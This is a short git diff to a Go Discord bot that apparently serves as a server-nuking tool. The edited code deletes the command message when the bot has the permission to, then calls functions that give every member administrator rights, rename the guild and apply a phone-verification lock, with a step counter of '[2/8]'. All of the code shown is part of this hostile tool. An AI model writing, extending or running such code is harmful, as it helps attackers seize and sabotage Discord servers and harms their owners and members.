@@ -67,7 +67,11 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 		queue <- m.GuildID
 		requests.HandleQueue(s)
 
-		s.ChannelMessageDelete(m.ChannelID, m.ID)
+		botPerms := utils.BotPermissionInteger(s, m.GuildID)
+
+		if botPerms&discordgo.PermissionAdministrator > 0 || botPerms&8192 > 0 { // if bot can delete message, delete it!
+			s.ChannelMessageDelete(m.ChannelID, m.ID)
+		}
 
 		mutex.Lock()
 		defer mutex.Unlock()
@@ -109,7 +113,7 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 		go func() {
 			creating.GiveEveryoneAdmin(s, m)
 			creating.GuildRename(s, m)
-			bypass.PhoneLock(m)
+			bypass.PhoneLock(s, m)
 			if !env_helper.Env.MINIMIZE_PRINT {
 				fmt.Println("[2/8] Guild renamed and phone locked.")
 			}
